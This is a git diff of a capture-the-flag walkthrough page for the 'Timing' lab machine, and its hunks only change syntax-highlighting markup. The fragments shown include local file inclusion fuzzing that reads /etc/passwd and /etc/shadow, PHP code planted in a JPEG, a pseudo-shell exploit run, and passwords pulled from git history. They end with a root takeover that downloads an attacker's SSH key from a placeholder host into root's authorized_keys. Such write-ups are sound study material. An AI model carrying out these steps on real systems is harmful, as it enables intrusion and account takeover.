@@ -61,8 +61,8 @@
 </ul>
 <h2 id="network-recon">Network Recon<a class="headerlink" href="#network-recon" title="Permanent link"> </a></h2>
 <p>A thorough nmap scan reveals only two open TCP ports (output abridged):</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ nmap -vv --reason -Pn -T4 -sV -sC --version-all -A --osscan-guess -p- <span class="m">10</span>.10.11.135
-$ nmap -vv --reason -Pn -T4 -sU -A --top-ports <span class="m">100</span> <span class="m">10</span>.10.11.135
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>nmap<span class="w"> </span>-vv<span class="w"> </span>--reason<span class="w"> </span>-Pn<span class="w"> </span>-T4<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>--version-all<span class="w"> </span>-A<span class="w"> </span>--osscan-guess<span class="w"> </span>-p-<span class="w"> </span><span class="m">10</span>.10.11.135
+$<span class="w"> </span>nmap<span class="w"> </span>-vv<span class="w"> </span>--reason<span class="w"> </span>-Pn<span class="w"> </span>-T4<span class="w"> </span>-sU<span class="w"> </span>-A<span class="w"> </span>--top-ports<span class="w"> </span><span class="m">100</span><span class="w"> </span><span class="m">10</span>.10.11.135
 </code></pre></div></div></div>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>PORT   STATE SERVICE REASON         VERSION
 
@@ -94,12 +94,12 @@ Aggressive OS guesses: Linux 4.15 - 5.6 (94%), Linux 5.3 - 5.4 (94%)
 </ul>
 <p>When we search for these using <code>searchsploit</code> or <a href="https://www.exploit-db.com/">exploitDB</a>, then we only find a possible Username Enumeration vulnerability for <code>OpenSSH 2.3 &lt; 7.7</code> (CVE-2018-15473). But this particular version appears to not be vulnerable. Metasploit's <code>scanner/ssh/ssh_enumusers</code> module only finds false positives.</p>
 <p>The only other noteworthy information at this stage is that the SSH server supports both password and public key logins:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ nmap -vv --reason -Pn -T4 -sV -p <span class="m">22</span> --script<span class="o">=</span><span class="s2">"banner,ssh2-enum-algos,ssh-hostkey,ssh-auth-methods"</span> <span class="m">10</span>.10.11.135
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>nmap<span class="w"> </span>-vv<span class="w"> </span>--reason<span class="w"> </span>-Pn<span class="w"> </span>-T4<span class="w"> </span>-sV<span class="w"> </span>-p<span class="w"> </span><span class="m">22</span><span class="w"> </span>--script<span class="o">=</span><span class="s2">"banner,ssh2-enum-algos,ssh-hostkey,ssh-auth-methods"</span><span class="w"> </span><span class="m">10</span>.10.11.135
 <span class="c1"># ...</span>
-<span class="p">|</span> ssh-auth-methods: 
-<span class="p">|</span>   Supported authentication methods: 
-<span class="p">|</span>     publickey
-<span class="p">|</span>_    password
+<span class="p">|</span><span class="w"> </span>ssh-auth-methods:<span class="w"> </span>
+<span class="p">|</span><span class="w">   </span>Supported<span class="w"> </span>authentication<span class="w"> </span>methods:<span class="w"> </span>
+<span class="p">|</span><span class="w">     </span>publickey
+<span class="p">|</span>_<span class="w">    </span>password
 </code></pre></div></div></div>
 <h2 id="http-server-on-port-80">HTTP Server on Port 80<a class="headerlink" href="#http-server-on-port-80" title="Permanent link"> </a></h2>
 <p>When we visit the web server, then we get redirected to a login (PHP) page.</p>
@@ -169,36 +169,36 @@ Upgrade-Insecure-Requests: 1
 </code></pre></div></div></div>
 <p>And created the following <a href="https://github.com/ffuf/ffuf/blob/master/ffufrc.example">FFUF config</a> as <code>config.ffuf</code>:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="k">[input]</span>
-    <span class="na">request</span> <span class="o">=</span> <span class="s">"request.txt"</span>
-<span class="s">    requestproto = "http"</span>
+<span class="w">    </span><span class="na">request</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"request.txt"</span>
+<span class="w">    </span><span class="na">requestproto</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"http"</span>
 
 <span class="k">[http]</span>
-    <span class="na">proxyurl</span> <span class="o">=</span> <span class="s">"http://127.0.0.1:8080"</span>
+<span class="w">    </span><span class="na">proxyurl</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"http://127.0.0.1:8080"</span>
 
 <span class="k">[general]</span>
-    <span class="na">colors</span> <span class="o">=</span> <span class="s">true</span>
-<span class="s">    verbose = true</span>
-<span class="s">    delay = ""</span>
-<span class="s">    maxtime = 0</span>
-<span class="s">    maxtimejob = 0</span>
-<span class="s">    quiet = false</span>
-<span class="s">    rate = 0</span>
-<span class="s">    stopon403 = false</span>
-<span class="s">    stoponall = false</span>
-<span class="s">    stoponerrors = false</span>
-<span class="s">    threads = 10</span>
+<span class="w">    </span><span class="na">colors</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">true</span>
+<span class="w">    </span><span class="na">verbose</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">true</span>
+<span class="w">    </span><span class="na">delay</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">""</span>
+<span class="w">    </span><span class="na">maxtime</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">0</span>
+<span class="w">    </span><span class="na">maxtimejob</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">0</span>
+<span class="w">    </span><span class="na">quiet</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">false</span>
+<span class="w">    </span><span class="na">rate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">0</span>
+<span class="w">    </span><span class="na">stopon403</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">false</span>
+<span class="w">    </span><span class="na">stoponall</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">false</span>
+<span class="w">    </span><span class="na">stoponerrors</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">false</span>
+<span class="w">    </span><span class="na">threads</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">10</span>
 
 <span class="k">[output]</span>
-    <span class="na">debuglog</span> <span class="o">=</span> <span class="s">"debug.log"</span>
-<span class="s">    outputfile = "output.json"</span>
-<span class="s">    outputformat = "json"</span>
-<span class="s">    outputcreateemptyfile = false</span>
+<span class="w">    </span><span class="na">debuglog</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"debug.log"</span>
+<span class="w">    </span><span class="na">outputfile</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"output.json"</span>
+<span class="w">    </span><span class="na">outputformat</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"json"</span>
+<span class="w">    </span><span class="na">outputcreateemptyfile</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">false</span>
 
 <span class="k">[matcher]</span>
-    <span class="na">status</span> <span class="o">=</span> <span class="s">"all"</span>
+<span class="w">    </span><span class="na">status</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"all"</span>
 
 <span class="k">[filter]</span>
-    <span class="na">size</span> <span class="o">=</span> <span class="s">"0"</span>
+<span class="w">    </span><span class="na">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"0"</span>
 </code></pre></div></div></div>
 <p>Note that I set Burp as proxy <code>http://127.0.0.1:8080</code>, so I can see the requests and responses later in Burp's history. Make sure Burp is actually running.</p>
 <p><a href="https://github.com/danielmiessler/SecLists">Seclists</a> has some wordlists for fuzzing. I used the following for the parameter key:</p>
@@ -221,18 +221,18 @@ Upgrade-Insecure-Requests: 1
 ../../../../proc/self/environ
 </code></pre></div></div></div>
 <p>Finally the terminal command looks like this then:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ ffuf -config ./config.ffuf -w /usr/share/seclists/Discovery/Web-Content/api/objects.txt:FUZZ -w ./lfi_linux_small.txt:FU2Z
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>ffuf<span class="w"> </span>-config<span class="w"> </span>./config.ffuf<span class="w"> </span>-w<span class="w"> </span>/usr/share/seclists/Discovery/Web-Content/api/objects.txt:FUZZ<span class="w"> </span>-w<span class="w"> </span>./lfi_linux_small.txt:FU2Z
 
 <span class="c1">#...</span>
-<span class="o">[</span>Status: <span class="m">200</span>, Size: <span class="m">25</span>, Words: <span class="m">3</span>, Lines: <span class="m">1</span><span class="o">]</span>
-<span class="p">|</span> URL <span class="p">|</span> http://10.10.11.135/image.php?img<span class="o">=</span>/etc/passwd
-    * FU2Z: /etc/passwd
-    * FUZZ: img
+<span class="o">[</span>Status:<span class="w"> </span><span class="m">200</span>,<span class="w"> </span>Size:<span class="w"> </span><span class="m">25</span>,<span class="w"> </span>Words:<span class="w"> </span><span class="m">3</span>,<span class="w"> </span>Lines:<span class="w"> </span><span class="m">1</span><span class="o">]</span>
+<span class="p">|</span><span class="w"> </span>URL<span class="w"> </span><span class="p">|</span><span class="w"> </span>http://10.10.11.135/image.php?img<span class="o">=</span>/etc/passwd
+<span class="w">    </span>*<span class="w"> </span>FU2Z:<span class="w"> </span>/etc/passwd
+<span class="w">    </span>*<span class="w"> </span>FUZZ:<span class="w"> </span>img
 
-<span class="o">[</span>Status: <span class="m">200</span>, Size: <span class="m">25</span>, Words: <span class="m">3</span>, Lines: <span class="m">1</span><span class="o">]</span>
-<span class="p">|</span> URL <span class="p">|</span> http://10.10.11.135/image.php?img<span class="o">=</span>/etc/shadow
-    * FUZZ: img
-    * FU2Z: /etc/shadow
+<span class="o">[</span>Status:<span class="w"> </span><span class="m">200</span>,<span class="w"> </span>Size:<span class="w"> </span><span class="m">25</span>,<span class="w"> </span>Words:<span class="w"> </span><span class="m">3</span>,<span class="w"> </span>Lines:<span class="w"> </span><span class="m">1</span><span class="o">]</span>
+<span class="p">|</span><span class="w"> </span>URL<span class="w"> </span><span class="p">|</span><span class="w"> </span>http://10.10.11.135/image.php?img<span class="o">=</span>/etc/shadow
+<span class="w">    </span>*<span class="w"> </span>FUZZ:<span class="w"> </span>img
+<span class="w">    </span>*<span class="w"> </span>FU2Z:<span class="w"> </span>/etc/shadow
 <span class="c1">#...</span>
 </code></pre></div></div></div>
 <p>A working parameter is quickly found:</p>
@@ -369,7 +369,7 @@ http://10.10.11.135/image.php?img=php://filter/convert.base64-encode/resource=im
 </code></pre></div></div></div>
 <p>These bars not very high. We can just append some PHP code to a valid JPEG file.</p>
 <p>For example this would work in attaching PHP code to a valid image file <code>example.jpg</code>:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="nb">echo</span> <span class="s2">"&lt;?php phpinfo() ?&gt;"</span> &gt;&gt; example.jpg
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="nb">echo</span><span class="w"> </span><span class="s2">"&lt;?php phpinfo() ?&gt;"</span><span class="w"> </span>&gt;&gt;<span class="w"> </span>example.jpg
 </code></pre></div></div></div>
 <p>After uploading this and guessing the correct filename we would see the output of the <code>phpinfo()</code> function.</p>
 <p>But it is a better idea to use a proper Python script to manipulate the jpg file before it is uploaded.</p>
@@ -491,104 +491,104 @@ http://10.10.11.135/image.php?img=php://filter/convert.base64-encode/resource=im
 <span class="n">pseudo_shell</span><span class="p">(</span><span class="n">url_webshell</span><span class="p">)</span>
 </code></pre></div></div></div>
 <p>The session string needs to be for an upgraded account.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ python3 exploit.py <span class="m">10</span>.10.11.135 <span class="s1">'PHPSESSID=gbdbhroavkbgihookd36f4ikns'</span> smile.jpg
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>python3<span class="w"> </span>exploit.py<span class="w"> </span><span class="m">10</span>.10.11.135<span class="w"> </span><span class="s1">'PHPSESSID=gbdbhroavkbgihookd36f4ikns'</span><span class="w"> </span>smile.jpg
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Pseudo Shell" src="/assets/img/timing_63_pseudo_shell.png"/></div></div></p>
 <h2 id="user-shell">User Shell<a class="headerlink" href="#user-shell" title="Permanent link"> </a></h2>
 <p>The database file for the webapp contains MySQL credentials:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt; cat /var/www/html/db_conn.php
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt;<span class="w"> </span>cat<span class="w"> </span>/var/www/html/db_conn.php
 &lt;?php
-<span class="nv">$pdo</span> <span class="o">=</span> new PDO<span class="o">(</span><span class="s1">'mysql:host=localhost;dbname=app'</span>, <span class="s1">'root'</span>, <span class="s1">'4_V3Ry_l0000n9_p422w0rd'</span><span class="o">)</span><span class="p">;</span>
+<span class="nv">$pdo</span><span class="w"> </span><span class="o">=</span><span class="w"> </span>new<span class="w"> </span>PDO<span class="o">(</span><span class="s1">'mysql:host=localhost;dbname=app'</span>,<span class="w"> </span><span class="s1">'root'</span>,<span class="w"> </span><span class="s1">'4_V3Ry_l0000n9_p422w0rd'</span><span class="o">)</span><span class="p">;</span>
 </code></pre></div></div></div>
 <p>Sadly the database does not contain anything useful and that password is not re-used elsewhere.</p>
 <p>But there is a backup of the webapp in <code>/opt/source-files-backup.zip</code>.</p>
 <p>Unzip it to <code>/tmp/</code> and you will find a <code>.git</code> repository directory.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt; mkdir /tmp/blub
-&gt; unzip /opt/source-files-backup.zip -d /tmp/blub
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt;<span class="w"> </span>mkdir<span class="w"> </span>/tmp/blub
+&gt;<span class="w"> </span>unzip<span class="w"> </span>/opt/source-files-backup.zip<span class="w"> </span>-d<span class="w"> </span>/tmp/blub
 &gt;
-&gt; ls -al /tmp/blub/backup
-total <span class="m">76</span>
-drwxr-xr-x <span class="m">6</span> www-data www-data <span class="m">4096</span> Jul <span class="m">20</span>  <span class="m">2021</span> .
-drwxr-xr-x <span class="m">3</span> www-data www-data <span class="m">4096</span> Apr <span class="m">25</span> <span class="m">19</span>:45 ..
-drwxr-xr-x <span class="m">8</span> www-data www-data <span class="m">4096</span> Jul <span class="m">20</span>  <span class="m">2021</span> .git
--rw-r--r-- <span class="m">1</span> www-data www-data  <span class="m">200</span> Jul <span class="m">20</span>  <span class="m">2021</span> admin_auth_check.php
--rw-r--r-- <span class="m">1</span> www-data www-data  <span class="m">373</span> Jul <span class="m">20</span>  <span class="m">2021</span> auth_check.php
--rw-r--r-- <span class="m">1</span> www-data www-data <span class="m">1268</span> Jul <span class="m">20</span>  <span class="m">2021</span> avatar_uploader.php
-drwxr-xr-x <span class="m">2</span> www-data www-data <span class="m">4096</span> Jul <span class="m">20</span>  <span class="m">2021</span> css
--rw-r--r-- <span class="m">1</span> www-data www-data   <span class="m">92</span> Jul <span class="m">20</span>  <span class="m">2021</span> db_conn.php
--rw-r--r-- <span class="m">1</span> www-data www-data <span class="m">3937</span> Jul <span class="m">20</span>  <span class="m">2021</span> footer.php
--rw-r--r-- <span class="m">1</span> www-data www-data <span class="m">1498</span> Jul <span class="m">20</span>  <span class="m">2021</span> header.php
--rw-r--r-- <span class="m">1</span> www-data www-data  <span class="m">507</span> Jul <span class="m">20</span>  <span class="m">2021</span> image.php
-drwxr-xr-x <span class="m">3</span> www-data www-data <span class="m">4096</span> Jul <span class="m">20</span>  <span class="m">2021</span> images
--rw-r--r-- <span class="m">1</span> www-data www-data  <span class="m">188</span> Jul <span class="m">20</span>  <span class="m">2021</span> index.php
-drwxr-xr-x <span class="m">2</span> www-data www-data <span class="m">4096</span> Jul <span class="m">20</span>  <span class="m">2021</span> js
--rw-r--r-- <span class="m">1</span> www-data www-data <span class="m">2074</span> Jul <span class="m">20</span>  <span class="m">2021</span> login.php
--rw-r--r-- <span class="m">1</span> www-data www-data  <span class="m">113</span> Jul <span class="m">20</span>  <span class="m">2021</span> logout.php
--rw-r--r-- <span class="m">1</span> www-data www-data <span class="m">3041</span> Jul <span class="m">20</span>  <span class="m">2021</span> profile.php
--rw-r--r-- <span class="m">1</span> www-data www-data <span class="m">1740</span> Jul <span class="m">20</span>  <span class="m">2021</span> profile_update.php
--rw-r--r-- <span class="m">1</span> www-data www-data  <span class="m">984</span> Jul <span class="m">20</span>  <span class="m">2021</span> upload.php
+&gt;<span class="w"> </span>ls<span class="w"> </span>-al<span class="w"> </span>/tmp/blub/backup
+total<span class="w"> </span><span class="m">76</span>
+drwxr-xr-x<span class="w"> </span><span class="m">6</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">4096</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>.
+drwxr-xr-x<span class="w"> </span><span class="m">3</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">4096</span><span class="w"> </span>Apr<span class="w"> </span><span class="m">25</span><span class="w"> </span><span class="m">19</span>:45<span class="w"> </span>..
+drwxr-xr-x<span class="w"> </span><span class="m">8</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">4096</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>.git
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">  </span><span class="m">200</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>admin_auth_check.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">  </span><span class="m">373</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>auth_check.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">1268</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>avatar_uploader.php
+drwxr-xr-x<span class="w"> </span><span class="m">2</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">4096</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>css
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">   </span><span class="m">92</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>db_conn.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">3937</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>footer.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">1498</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>header.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">  </span><span class="m">507</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>image.php
+drwxr-xr-x<span class="w"> </span><span class="m">3</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">4096</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>images
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">  </span><span class="m">188</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>index.php
+drwxr-xr-x<span class="w"> </span><span class="m">2</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">4096</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>js
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">2074</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>login.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">  </span><span class="m">113</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>logout.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">3041</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>profile.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w"> </span><span class="m">1740</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>profile_update.php
+-rw-r--r--<span class="w"> </span><span class="m">1</span><span class="w"> </span>www-data<span class="w"> </span>www-data<span class="w">  </span><span class="m">984</span><span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w">  </span><span class="m">2021</span><span class="w"> </span>upload.php
 </code></pre></div></div></div>
 <p>The commit log shows an interesting entry about an update in <code>db_conn.php</code>:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt; git --no-pager -C /tmp/blub/backup log
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt;<span class="w"> </span>git<span class="w"> </span>--no-pager<span class="w"> </span>-C<span class="w"> </span>/tmp/blub/backup<span class="w"> </span>log
 
-commit 16de2698b5b122c93461298eab730d00273bd83e
-Author: grumpy &lt;grumpy@localhost.com&gt;
-Date:   Tue Jul <span class="m">20</span> <span class="m">22</span>:34:13 <span class="m">2021</span> +0000
+commit<span class="w"> </span>16de2698b5b122c93461298eab730d00273bd83e
+Author:<span class="w"> </span>grumpy<span class="w"> </span>&lt;grumpy@localhost.com&gt;
+Date:<span class="w">   </span>Tue<span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w"> </span><span class="m">22</span>:34:13<span class="w"> </span><span class="m">2021</span><span class="w"> </span>+0000
 
-    db_conn updated
+<span class="w">    </span>db_conn<span class="w"> </span>updated
 
-commit e4e214696159a25c69812571c8214d2bf8736a3f
-Author: grumpy &lt;grumpy@localhost.com&gt;
-Date:   Tue Jul <span class="m">20</span> <span class="m">22</span>:33:54 <span class="m">2021</span> +0000
+commit<span class="w"> </span>e4e214696159a25c69812571c8214d2bf8736a3f
+Author:<span class="w"> </span>grumpy<span class="w"> </span>&lt;grumpy@localhost.com&gt;
+Date:<span class="w">   </span>Tue<span class="w"> </span>Jul<span class="w"> </span><span class="m">20</span><span class="w"> </span><span class="m">22</span>:33:54<span class="w"> </span><span class="m">2021</span><span class="w"> </span>+0000
 
-    init
+<span class="w">    </span>init
 </code></pre></div></div></div>
 <p>Restore the previous commit and you will find a different password in the file:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt; git --no-pager -C /tmp/blub/backup checkout e4e214696159a25c69812571c8214d2bf8736a3f
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt;<span class="w"> </span>git<span class="w"> </span>--no-pager<span class="w"> </span>-C<span class="w"> </span>/tmp/blub/backup<span class="w"> </span>checkout<span class="w"> </span>e4e214696159a25c69812571c8214d2bf8736a3f
 &gt;
-&gt; cat /tmp/blub/backup/db_conn.php
+&gt;<span class="w"> </span>cat<span class="w"> </span>/tmp/blub/backup/db_conn.php
 &lt;?php
-<span class="nv">$pdo</span> <span class="o">=</span> new PDO<span class="o">(</span><span class="s1">'mysql:host=localhost;dbname=app'</span>, <span class="s1">'root'</span>, <span class="s1">'S3cr3t_unGu3ss4bl3_p422w0Rd'</span><span class="o">)</span><span class="p">;</span>
+<span class="nv">$pdo</span><span class="w"> </span><span class="o">=</span><span class="w"> </span>new<span class="w"> </span>PDO<span class="o">(</span><span class="s1">'mysql:host=localhost;dbname=app'</span>,<span class="w"> </span><span class="s1">'root'</span>,<span class="w"> </span><span class="s1">'S3cr3t_unGu3ss4bl3_p422w0Rd'</span><span class="o">)</span><span class="p">;</span>
 </code></pre></div></div></div>
 <p>This is also the SSH password for user <code>aaron</code>.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ ssh aaron@10.10.11.135
-password: S3cr3t_unGu3ss4bl3_p422w0Rd
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>ssh<span class="w"> </span>aaron@10.10.11.135
+password:<span class="w"> </span>S3cr3t_unGu3ss4bl3_p422w0Rd
 </code></pre></div></div></div>
 <h2 id="root">Root<a class="headerlink" href="#root" title="Permanent link"> </a></h2>
 <p>The Privilege Escalation is rather straight forward.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>aaron@timing:~$ sudo -l
-Matching Defaults entries <span class="k">for</span> aaron on timing:
-    env_reset, mail_badpass, <span class="nv">secure_path</span><span class="o">=</span>/usr/local/sbin<span class="se">\:</span>/usr/local/bin<span class="se">\:</span>/usr/sbin<span class="se">\:</span>/ur/bin<span class="se">\:</span>/sbin<span class="se">\:</span>/bin<span class="se">\:</span>/snap/bin
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>aaron@timing:~$<span class="w"> </span>sudo<span class="w"> </span>-l
+Matching<span class="w"> </span>Defaults<span class="w"> </span>entries<span class="w"> </span><span class="k">for</span><span class="w"> </span>aaron<span class="w"> </span>on<span class="w"> </span>timing:
+<span class="w">    </span>env_reset,<span class="w"> </span>mail_badpass,<span class="w"> </span><span class="nv">secure_path</span><span class="o">=</span>/usr/local/sbin<span class="se">\:</span>/usr/local/bin<span class="se">\:</span>/usr/sbin<span class="se">\:</span>/ur/bin<span class="se">\:</span>/sbin<span class="se">\:</span>/bin<span class="se">\:</span>/snap/bin
 
-User aaron may run the following commands on timing:
-    <span class="o">(</span>ALL<span class="o">)</span> NOPASSWD: /usr/bin/netutils
+User<span class="w"> </span>aaron<span class="w"> </span>may<span class="w"> </span>run<span class="w"> </span>the<span class="w"> </span>following<span class="w"> </span>commands<span class="w"> </span>on<span class="w"> </span>timing:
+<span class="w">    </span><span class="o">(</span>ALL<span class="o">)</span><span class="w"> </span>NOPASSWD:<span class="w"> </span>/usr/bin/netutils
 </code></pre></div></div></div>
 <p><code>sudo /usr/bin/netutils</code> allows you to download a file into the current working directory with root permissions.</p>
 <p>On your own machine generate private and public SSH keys:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>ssh-keygen -t rsa -b <span class="m">4096</span> -f ./id_rsa
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>ssh-keygen<span class="w"> </span>-t<span class="w"> </span>rsa<span class="w"> </span>-b<span class="w"> </span><span class="m">4096</span><span class="w"> </span>-f<span class="w"> </span>./id_rsa
 </code></pre></div></div></div>
 <p>Rename the public key to some custom name.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>mv id_rsa.pub muesli
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>mv<span class="w"> </span>id_rsa.pub<span class="w"> </span>muesli
 </code></pre></div></div></div>
 <p>Start an http server in the directory where your keys are located.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ sudo python3 -m http.server <span class="m">80</span>
-Serving HTTP on <span class="m">0</span>.0.0.0 port <span class="m">80</span> <span class="o">(</span>http://0.0.0.0:80/<span class="o">)</span> ...
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>sudo<span class="w"> </span>python3<span class="w"> </span>-m<span class="w"> </span>http.server<span class="w"> </span><span class="m">80</span>
+Serving<span class="w"> </span>HTTP<span class="w"> </span>on<span class="w"> </span><span class="m">0</span>.0.0.0<span class="w"> </span>port<span class="w"> </span><span class="m">80</span><span class="w"> </span><span class="o">(</span>http://0.0.0.0:80/<span class="o">)</span><span class="w"> </span>...
 </code></pre></div></div></div>
 <p>On the target create a symbolic link to root's authorized_keys file with the same name as your renamed public key.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>aaron@timing:~$ ln -s /root/.ssh/authorized_keys muesli
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>aaron@timing:~$<span class="w"> </span>ln<span class="w"> </span>-s<span class="w"> </span>/root/.ssh/authorized_keys<span class="w"> </span>muesli
 </code></pre></div></div></div>
 <p>Use netutils to overwrite the symlink filename with your public key.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>aaron@timing:~$ sudo /usr/bin/netutils
-netutils v0.1
-Select one option:
-<span class="o">[</span><span class="m">0</span><span class="o">]</span> FTP
-<span class="o">[</span><span class="m">1</span><span class="o">]</span> HTTP
-<span class="o">[</span><span class="m">2</span><span class="o">]</span> Quit
-Input &gt;&gt; <span class="m">1</span>
-Enter Url: http://&lt;yourip&gt;/muesli
